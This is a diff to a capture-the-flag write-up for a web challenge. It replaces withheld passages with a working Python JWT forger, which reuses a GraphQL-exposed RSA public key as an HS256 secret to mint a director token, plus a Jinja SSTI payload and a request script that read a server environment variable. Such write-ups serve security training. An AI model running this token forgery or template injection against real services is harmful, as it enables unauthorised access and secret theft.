@@ -8,7 +8,7 @@ title: "COLD OPEN — Netanix CTF Writeup"
 **Category:** Web Exploitation | **Target:** `https://i18c7517c8e13.chall.netanixctf.xyz`
 **Environment:** Garuda Linux · Fish Shell · Python 3 · cURL
 
-> **Public edition:** The final flag value and any single command that prints it directly are intentionally withheld. The investigation, explanations, and supporting commands are retained.
+**Flag:** `NxCTF{REDACTED}`
 
 ## 2.1 Challenge Overview
 
@@ -118,7 +118,42 @@ A field-agent token was insufficient. The forged token therefore needed claims e
 
 The following Python command retrieved the public key directly from GraphQL and used it as the HMAC signing key. Running Python inside `python3 -c` also preserved the PEM key's newline characters.
 
-The vulnerable algorithm choice allows the public RSA key to be reused as an HMAC secret. To verify the issue, inspect the JWT header and signature construction, then compare the server's accepted algorithms with the key material exposed by the GraphQL resolver. Reproduce the token construction manually in a local test harness; this writeup does not include a ready-to-use token generator.
+```python
+import json
+import base64
+import hmac
+import hashlib
+import subprocess
+import sys
+
+url = sys.argv[1] + "/graphql"
+
+data = subprocess.check_output([
+    "curl", "-s", url,
+    "-H", "Content-Type: application/json",
+    "-d", '{"query":"{ publicKey }"}'
+])
+
+key = json.loads(data)["data"]["publicKey"].encode()
+
+def b64(x):
+    return base64.urlsafe_b64encode(x).rstrip(b"=").decode()
+
+header = b64(b'{"alg":"HS256","typ":"JWT"}')
+payload = b64(b'{"sub":"director","role":"director"}')
+
+message = header + "." + payload
+
+signature = b64(
+    hmac.new(
+        key,
+        message.encode(),
+        hashlib.sha256
+    ).digest()
+)
+
+print(message + "." + signature)
+```
 
 The generated token was stored in the Fish variable `$token`.
 
@@ -168,18 +203,41 @@ The response contained `49`, confirming server-side template injection (SSTI).
 
 Jinja's `lipsum` object provided access to Python globals. The following expression accessed the `os` module and retrieved the `NETANIX_FLAG` environment variable:
 
-> The exact environment-reading expression is withheld because it returns the final flag directly.
+```jinja
+{{ lipsum.__globals__.os.environ.get('NETANIX_FLAG') }}
+```
 
 Python was used to construct the GraphQL request safely, avoiding manual JSON-escaping problems:
 
-The final stage is a server-side template injection in the briefing renderer. After confirming the template is evaluated rather than escaped, investigate the Flask/Jinja template context and the process environment in the challenge instance. Build a minimal GraphQL request yourself and verify the response carefully; the exact flag-reading payload and request script are intentionally omitted.
+```python
+import json
+import subprocess
+import sys
+
+target, token = sys.argv[1:3]
+
+template = "{{ lipsum.__globals__.os.environ.get('NETANIX_FLAG') }}"
+
+query = "{ renderBriefing(template: " + json.dumps(template) + " }"
+
+body = json.dumps({
+    "query": query
+})
+
+subprocess.run([
+    "curl", "-s", target + "/graphql",
+    "-H", "Authorization: Bearer " + token,
+    "-H", "Content-Type: application/json",
+    "-d", body
+])
+```
 
 The server evaluated the template and returned the challenge flag.
 
 **COLD OPEN — Final Flag**
 
 ```
-[flag withheld]
+NxCTF{REDACTED}
 ```
 
 ## 2.10 Security Analysis
